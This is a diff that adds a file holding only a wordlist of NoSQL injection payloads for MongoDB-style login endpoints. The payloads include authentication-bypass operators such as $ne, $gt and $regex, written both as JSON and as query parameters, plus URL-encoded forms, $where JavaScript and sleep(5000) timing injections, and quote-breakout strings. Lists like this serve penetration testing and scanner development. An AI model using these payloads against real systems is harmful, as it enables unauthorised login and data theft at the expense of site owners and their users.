@@ -1,0 +1,105 @@
+{"$ne": null}
+{"$ne": ""}
+{"$ne": true}
+{"$gt": ""}
+{"$gte": ""}
+{"$lt": "~"}
+{"$lte": "~"}
+{"$regex": ".*"}
+{"$regex": "^.*$"}
+{"$exists": true}
+{"$in": ["admin", "root"]}
+{"$nin": []}
+{"$eq": "admin"}
+{"$options": "i"}
+{"$where": "sleep(5000)"}
+{"$where": "function(){return true;}"}
+{"$where": "this.username == 'admin'"}
+{"$where": "return true"}
+{"$where": "return 1==1"}
+{"$or": []}
+{"$or": [{"username": "admin"}, {"password": {"$ne": ""}}]}
+{"$and": [{"username": {"$ne": null}}, {"password": {"$ne": null}}]}
+{"username": {"$ne": null}, "password": {"$ne": null}}
+{"username": {"$ne": ""}, "password": {"$ne": ""}}
+{"username": "admin", "password": {"$ne": ""}}
+{"username": "admin", "password": {"$gt": ""}}
+{"username": "admin", "password": {"$ne": null}}
+{"username": {"$regex": "^adm"}, "password": {"$regex": "^.*"}}
+{"username": {"$regex": "admin", "$options": "i"}, "password": {"$ne": ""}}
+{"username": {"$in": ["admin", "administrator"]}, "password": {"$ne": ""}}
+{"username": {"$exists": true}, "password": {"$exists": true}}
+{"username": "admin", "password": "admin"}
+{"username": {"$eq": "admin"}, "password": {"$eq": "admin"}}
+{"$expr": {"$eq": ["$password", "$password"]}}
+{"$function": {"body": "function(){return true;}", "args": [], "lang": "js"}}
+{"username": {"$type": "string"}, "password": {"$ne": ""}}
+{"username": {"$mod": [1, 0]}, "password": {"$ne": ""}}
+{"username": {"$all": ["admin"]}, "password": {"$ne": ""}}
+{"username": {"$size": 1}, "password": {"$ne": ""}}
+{"username": {"$not": {"$eq": "x"}}, "password": {"$ne": ""}}
+{"username": {"$nor": [{"$eq": "x"}]}, "password": {"$ne": ""}}
+username[$ne]=null&password[$ne]=null
+username[$ne]=&password[$ne]=
+username[$gt]=&password[$gt]=
+username[$gte]=&password[$gte]=
+username[$lt]=~&password[$lt]=~
+username[$regex]=.*&password[$regex]=.*
+username[$regex]=^admin&password[$regex]=^.*
+username[$exists]=true&password[$exists]=true
+username[$in][]=admin&password[$in][]=admin
+username[$in][]=admin&username[$in][]=root&password[$ne]=
+username[$nin][]=x&password[$ne]=
+username[$eq]=admin&password[$ne]=
+username[$where]=sleep(5000)&password[$ne]=
+username[$where]=function(){return true;}&password[$ne]=
+username[$or][0][username]=admin&username[$or][1][password][$ne]=
+user[$ne]=null&pass[$ne]=null
+email[$ne]=null&password[$ne]=null
+login[$regex]=.*&password[$ne]=
+username=admin&password[$ne]=null
+{"username":{"$ne":null},"password":{"$ne":null}}
+{"email":{"$regex":".*"},"password":{"$regex":".*"}}
+{"token":{"$ne":null}}
+{"id":{"$gt":""}}
+%7B%22%24ne%22%3Anull%7D
+%7B%22%24gt%22%3A%22%22%7D
+%7B%22%24regex%22%3A%22.%2A%22%7D
+%7B%22%24where%22%3A%22sleep(5000)%22%7D
+username%5B%24ne%5D%3Dnull
+username%5B%24regex%5D%3D.%2A
+username%5B%24gt%5D%3D
+' || 1==1//
+' || 1==1||'
+' || 1==1 || '1'=='1
+' && this.password.match(/.*/)//
+" || 1==1//
+" || ""=="
+'; return true; var foo='
+';return true;//
+'; return true; //
+'; sleep(5000); //
+'; sleep(5000); var x='
+' || sleep(5000) || '
+' || sleep(5000) || '1'=='1
+admin'--
+admin"--
+admin' || '1'=='1--
+admin' || '1'=='1//
+admin' || true || '
+admin" || true || "
+1' || '1'=='1
+1" || "1"=="1
+" || "1"=="1
+1; return true; var x='
+this.password == this.password
+this.username == 'admin'
+this.role == 'admin'
+$where=sleep(5000)
+$where=return true
+$where=this.username=="admin"
+$regex=.*
+$ne=null
+$gt=
+admin' || this.role == 'admin' || '
+' || this.role == 'admin' || 'x'=='x
